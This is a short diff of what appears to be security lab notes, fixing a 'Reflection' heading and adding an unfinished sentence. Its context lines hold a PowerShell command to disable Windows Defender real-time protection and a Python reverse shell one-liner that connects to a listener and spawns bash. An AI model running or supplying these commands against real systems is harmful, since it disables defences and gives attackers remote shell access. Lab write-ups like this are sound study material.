@@ -19,4 +19,5 @@ to turn off Windows Defender use `Set-MpPreference -DisableRealtimeMonitoring $t
 
 to get a python reverse shell use `python3 -c 'import sys, os, socket, pty;s=socket.socket(socket.AF_INET, socket.SOCK_STREAM);s.connect(('10.0.17.103',4449));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn('/bin/bash');"`
 
-## refelction
+## Reflection
+This lab was 
